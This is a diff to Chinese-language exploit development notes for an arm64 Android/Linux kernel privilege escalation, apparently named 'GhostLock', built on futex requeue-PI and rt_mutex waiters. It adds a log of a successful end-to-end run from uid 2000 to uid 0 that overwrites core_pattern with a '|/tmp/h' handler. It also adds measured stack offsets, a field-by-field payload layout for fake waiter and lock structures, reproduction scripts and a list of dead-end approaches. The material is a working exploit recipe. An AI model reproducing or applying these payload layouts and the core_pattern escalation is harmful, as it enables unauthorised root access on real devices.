@@ -184,6 +184,9 @@ pi_blocked_on 0x998 / cred 0x8a8 / real_cred 0x8a0 / pid 0x6f0 / tasks 0x5f0；
 
 ## 六、已排除的路径（**不要重复尝试**）
 
+> 依据列里的 `Rnn` 指已归档的第 nn 轮笔记（2026-12-11 清理时移出 `notes/`，
+> 可用 `git log --diff-filter=D -- notes/ROUNDnn*` 取回）。
+
 | 思路 | 结论 | 依据 |
 |---|---|---|
 | 用户空间 fake `rt_mutex` | PAN 拦截（PTE 有效但 AP 禁 EL1） | R31 |
@@ -193,6 +196,10 @@ pi_blocked_on 0x998 / cred 0x8a8 / real_cred 0x8a0 / pid 0x6f0 / tasks 0x5f0；
 | OOPS 横幅从 tty 读回 | 不进 tty 输入队列（40 秒零命中） | R37 |
 | `syslog(2)` 读内核日志 | EPERM（`dmesg_restrict=1`） | R37 |
 | `/dev/kmsg` 读 OOPS | uid 2000 EPERM | R34 |
+| `/dev/kmsg` **写** | `devkmsg_write()` 开头 `if (!user \|\| len > LOG_LINE_MAX) return -EINVAL`；`devkmsg_open()` 对 `O_WRONLY` 直接返回 0、不建 `private_data` ⇒ `user` 恒 NULL、写恒 `EINVAL`（uid=0 也一样） | `work/logs/kmsg-r1.log` |
+| `printk_devkmsg` sysctl 放宽限流 | `.mode=0644` 改不了；且默认 `interval=5 jiffies / burst=100`，限流本来就不是瓶颈 | 外援 B/C 轮 |
+| CFI 影子表当落点 | 本树没有 `__cfi_shadow`；`cfi_shadow` 是运行期按页分配、RCU 发布的指针 | 外援 D 轮 |
+| 静态 `.bss` 里挑"肯定全零"的缓冲 | `g_secboot_buffer` 会被安全启动流程写入（`load_image.c:392,468`），真机上不能假设为零 | 见 DEVICE §五 |
 | KernelSnitch 扩展到内核地址 | `access_ok` 挡死（`addr_limit`） | R34 |
 | `slabinfo` | 0400；`kpageflags`/`kpagecount` | R39 |
 | `numa_maps` | `CONFIG_NUMA` 未开 | R39 |
@@ -226,3 +233,164 @@ pi_blocked_on 0x998 / cred 0x8a8 / real_cred 0x8a0 / pid 0x6f0 / tasks 0x5f0；
 | `work/diag/gdbout.txt` | `mm_users=0 / mm_count=8` |
 | `work/diag/gdbout2.txt` | churn 后 `mm_count=1` |
 | `work/analysis/rtac.txt` | `rt_mutex_adjust_prio_chain` 反汇编 |
+| `work/logs/r50-take-r28.log` | 目标 order-3 slab 丢弃 + 被可控内容重占（GDB 直读） |
+| `work/logs/gl-r2.log` | **端到端 uid 2000 → uid 0**（`Uid: 0 0 0 0`、`CapEff 0x7fffffffff`） |
+| `work/diag/geo3-r1.txt` | 载体缓冲区实测在 `stack+0x3870` |
+| `work/diag/geo4-r1.txt` | `pi_blocked_on` 实测在 `stack+0x3bf0`（两个线程一致） |
+| `work/logs/groom2-r2.log` | 对齐的"每块释放一个"每次正好 +1 次插入；drain 发生在**第 15 次** |
+| `work/logs/groom2-r5.log` | **无 `shrink` 下目标 slab 被丢弃**：`42→41`、`1512→1476` |
+| `work/logs/noshrink2-r7.log` | 同一配方端口进 exploit 后一块都没丢（drain 有发生） |
+| `work/diag/near-r1.txt` | spray 之后 `S±0x40000` 内找不到 marker |
+| `work/diag/mmref-r4.txt`、`r5.txt` | `mm_users=mm_count=0`，但 `36/36` 槽位完好 ⇒ 目标 slab 未丢 |
+| `work/logs/kmsg-r1.log` | `/dev/kmsg` 写恒 `EINVAL` 的复现 |
+| `work/logs/gl-r3.log` | 回收没抢到 → `soft lockup` 15 分钟不 panic |
+| `work/logs/gl-r4.log` | in-boot 重试被否决：侧信道被污染 + 挂住的 worker 最终 oops 到 panic |
+
+---
+
+## 八、端到端（本轮新增）
+
+`work/logs/gl-r2.log`，默认 cmdline（KASLR 打开）：
+
+```
+[ks] MM_LEAKED=0xffffffd43722b100
+[leak] mm=0xffffffd43722b100 target_page=0xffffffd437228000 state=1
+[reclaim] DIAG after shrink: total_objects=108 slabs=3 ...
+[reclaim] order3 spray: armed=1 xattr=256
+[gl] page S=0xffffffd437228000 lock=0xffffffd437228060 W=0xffffffd4372280e0 fops=0xffffffd437228220
+[gl] now uid=2000 euid=2000
+[gl] CMP_REQUEUE_PI=-1 errno=35 (Resource deadlock avoided)
+[gl] carrier landed on tid 3656; triggering walk
+[gl] write stage rc=0
+[gl] core_pattern now = '|/tmp/h h
+MARK_CORE_RAN uid=0 euid=0
+CapEff:	0000007fffffffff
+Uid:	0	0	0	0
+[gl] RESULT: uid 2000 -> uid 0 via GhostLock + core_pattern
+```
+
+`target_page == S` —— 泄漏出来的 `mm_struct` 所在页就是后来被我们布置成
+fake lock / fake waiter / fake fops 的那一页。全过程无 `kernel BUG`、
+无缺页 Oops。细节与三条前提限制见
+[END-TO-END.md](END-TO-END.md)。
+
+---
+
+## 九、栈几何：两个深度都是 guest 内实测（不是推算）
+
+这些数字是**编译器产物**，`build/kout-arm64` 每次重建都必须重新量
+（`scripts/measure-carriers.py` 头部也这么写）。
+
+### 方法：不依赖 gdb 断点
+
+QEMU 的 gdbstub **不支持 `Z1` 硬件断点**（`hbreak` 被接受但永不命中，
+`continue` 会一直挂住）。所以改成"让内核自己留下指纹、host 直接读内存"：
+
+- **载体侧**：线程 `glcarr` 用 `0x41` 填满 1288 字节，发**唯一一次**
+  `ioctl(/dev/hwlog_exception, 0xad01, buf)`，之后纯用户态自旋（不再进内核）。
+  内核栈不会被回收，host 扫栈就能找到这串 `0x41`。
+- **waiter 侧**：线程 `glwait` 走完整 `-EDEADLK` 时序，回滚时
+  `remove_waiter()` 清的是**调用者**的 `pi_blocked_on`，所以 `glwait` 的
+  `task_struct->pi_blocked_on`（`0x998`）仍指向自己栈上那个 waiter。
+  host 直读该字段，得到 stamp 必须覆盖的绝对地址。
+  线程不在 `init_task.tasks` 上（那串只有组长），要走
+  `leader->thread_group`（`0x7a0`）才能枚举兄弟线程。
+
+### 实测
+
+```
+载体（work/diag/geo3-r1.txt）:  glcarr stack=0xffffffc0777bc000  命中 0xffffffc0777bf870
+                                => 缓冲区 = stack + 0x3870
+waiter（work/diag/geo4-r1.txt）: tid=207 stack=0xffffffc07779c000 pibo=0xffffffc07779fbf0 off=0x3bf0
+                                tid=208 stack=0xffffffc0776dc000 pibo=0xffffffc0776dfbf0 off=0x3bf0
+```
+
+两个线程都是 `stack + 0x3bf0`（一个是 `WAIT_REQUEUE_PI` 的 waiter，
+另一个阻塞在 `LOCK_PI`），互为印证；同一次运行 `CMP_REQUEUE_PI=-1 errno=35`。
+
+### 结果
+
+```
+waiter  = stack + 0x3bf0
+carrier = stack + 0x3870            (1288 字节 → 覆盖到 0x3d78)
+offset  = 0x380
+入口帧  E = stack + 0x3e60          (0x3870 + 0x5f0)
+```
+
+| 字段 | 偏移 | payload 下标 |
+|---|---|---|
+| `tree_entry.__rb_parent_color`（写入值） | +0x00 | 0x380 |
+| `tree_entry.rb_right` | +0x08 | 0x388 |
+| `tree_entry.rb_left`（写入目标） | +0x10 | 0x390 |
+| `pi_tree_entry` | +0x18 | 0x398 |
+| `task` | +0x30 | 0x3b0 |
+| `lock` | +0x38 | 0x3b8 |
+| `major_prio` / `major_only` | +0x40 | 0x3c0 / 0x3c4 |
+| `qos` / `vip_prio` | +0x48 | 0x3c8 / 0x3cc |
+| `prio` | +0x50 | 0x3d0 |
+| `deadline` | +0x58 | 0x3d8 |
+
+需要 0x3e0 = 992 字节 < 载体上限 0x508 = 1288。
+
+`&rt_waiter` 相对 E 的深度是 `0x3e60-0x3bf0 = 0x270`，而不是静态推算的
+`SyS_futex 0x80 + do_futex 0x120 + fwrp 0x1c0 - 0x90 = 0x2d0`。差 0x60 ——
+`do_futex` 很大，各分支各有自己的 `sub sp`。**这就是必须实测的原因。**
+
+复现：
+
+```bash
+bash work/diag/georun2.sh geo3-r1     # exploit/build/geo_probe2
+bash work/diag/georun4.sh geo4-r1     # exploit/build/geo_probe3
+```
+
+两个脚本都用 `EXTRA_CMDLINE=nokaslr`，这样符号取链接时地址，gdb 脚本不必先算 slide。
+
+---
+
+## 十、内核确实解引用了我们填的指针（三次对照）
+
+同一程序、同一偏移、同一时序，**只改 `waiter->lock` 的 8 个字节**：
+
+| 填入的 `lock` | 内核报错地址 | PC |
+|---|---|---|
+| `0` | `00000000` | `_raw_spin_trylock+0x1c` |
+| `0xdead0000dead0000` | `dead0000dead0000` | 同上 |
+| `0xdead0000dead1111` | `dead0000dead1111` | 同上 |
+
+崩溃地址精确等于填入值 ⇒ 内核把 `waiter->lock` 当 `struct rt_mutex *`，
+取它的 `wait_lock`（偏移 0）。这排除了"崩溃是内核自伤"那一类可能。
+
+载体之后 **T 只许发一次系统调用**：每多发一个 syscall，都会在同一深度压入
+新帧，把刚写好的 1288 字节整段覆盖（第 20 轮踩过）。
+
+### 写路径的源码级语义（`build/Code_Opensource/kernel/`，均本地可查）
+
+```c
+/* include/linux/rbtree_augmented.h:163-201 */
+if (leftmost && node == *leftmost)
+        *leftmost = rb_next(node);
+...
+} else if (!child) {                     /* rb_left != NULL, rb_right == NULL */
+        tmp->__rb_parent_color = pc = node->__rb_parent_color;
+        parent = __rb_parent(pc);
+        __rb_change_child(node, tmp, parent, root);
+        rebalance = NULL;                /* 不调用 ____rb_erase_color() */
+}
+```
+
+⇒ `*(tmp) = pc`（`tmp` = `node->rb_left`，`pc` = `node->__rb_parent_color`），
+附带 `__rb_change_child()` 会把 `tmp` 写到 `parent+8` 或 `parent+0x10`
+（`parent = pc & ~3`；`pc & 1` 是颜色位，`RB_BLACK=1`）。
+
+### 一个硬前置条件（`.bss` 路线必须先解决）
+
+```c
+/* kernel/locking/rtmutex.c:678-681 */
+prerequeue_top_waiter = rt_mutex_top_waiter(lock);   /* 无条件 */
+rt_mutex_dequeue(lock, waiter);
+```
+
+`rt_mutex_top_waiter()` 读 `lock->waiters.rb_leftmost`，`rb_entry()` 的成员是
+偏移 0 的 `tree_entry`，随后 `BUG_ON(w->lock != lock)`。所以
+`rb_leftmost == NULL` 的全零页当 `lock` 用会在 `:678` 直接读 `0x38` 崩掉。
+详见 [OPEN-PROBLEMS.md §2](OPEN-PROBLEMS.md)。
